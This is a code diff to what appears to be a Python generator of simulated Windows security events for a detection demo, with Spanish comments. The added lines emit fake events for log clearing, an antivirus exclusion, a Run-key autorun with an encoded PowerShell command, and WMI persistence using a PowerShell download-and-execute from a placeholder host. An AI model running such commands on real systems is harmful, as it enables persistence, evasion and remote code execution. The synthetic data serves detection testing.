@@ -49,6 +49,13 @@ def generate():
          details={'ev': 4720, 'accion': 'usuario_creado'})
     emit(23, 'defense_status', 'windows',
          details={'desactivado': True, 'que': 'antivirus en tiempo real (Microsoft Defender)', 'antivirus': False, 'firewall': True})
+    # Evasión, anti-forense y persistencia avanzada (v0.7):
+    emit(24, 'log_cleared', 'windows', details={'registro': 'Security', 'ev': 1102})
+    emit(24.5, 'autorun', 'windows',
+         details={'nombre': 'Updater', 'comando': 'powershell -enc SQBFAFgA...', 'ubicacion': 'HKCU\\...\\Run', 'sospechoso': True})
+    emit(25, 'av_exclusion', 'windows', details={'tipo': 'ruta', 'ruta': 'C:\\Users\\Public\\tmp'})
+    emit(25.5, 'wmi_persistence', 'windows',
+         details={'nombre': 'EvilConsumer', 'comando': "powershell -nop -c IEX(New-Object Net.WebClient).DownloadString('http://demo.invalid/w')", 'clase': 'CommandLineEventConsumer'})
     # Eventos legítimos para demostrar que no todo se etiqueta como amenaza.
     for i in range(12):
         emit(24+i, 'auth_success', 'windows', user=f'usuario{i%3}', src_ip='192.0.2.20')
